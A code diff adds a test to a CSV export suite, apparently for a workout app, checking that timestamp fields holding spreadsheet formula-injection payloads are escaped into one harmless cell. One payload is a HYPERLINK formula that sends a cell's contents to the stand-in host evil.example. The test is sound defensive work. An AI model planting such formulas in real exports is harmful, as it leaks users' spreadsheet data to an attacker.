@@ -175,6 +175,17 @@ describe('csvChunks', () => {
     expect(text).toContain(",'+Run,");
   });
 
+  it.each([
+    [
+      'Jan 1 2026 10:00 (,"=HYPERLINK(""http://evil.example/?""&G2,""Open"")",)',
+      `"Jan 1 2026 10:00 (,""=HYPERLINK(""""http://evil.example/?""""&G2,""""Open"""")"",)"`,
+    ],
+    ['=HYPERLINK("x") 1 Jan 2026 10:00', `"'=HYPERLINK(""x"") 1 Jan 2026 10:00"`],
+  ])('keeps the start and end %j in one harmless cell', async (instant, written) => {
+    const { text } = await write({ runs: [outdoor('r', { start: instant, end: instant })] });
+    expect(rows(text)[1]).toContain(`r,2026-12-10,${written},${written},Workout,`);
+  });
+
   it('writes only the header without runs', async () => {
     const { text } = await write({ runs: [] });
     expect(text).toBe(`\uFEFF${HEADER}\r\n`);
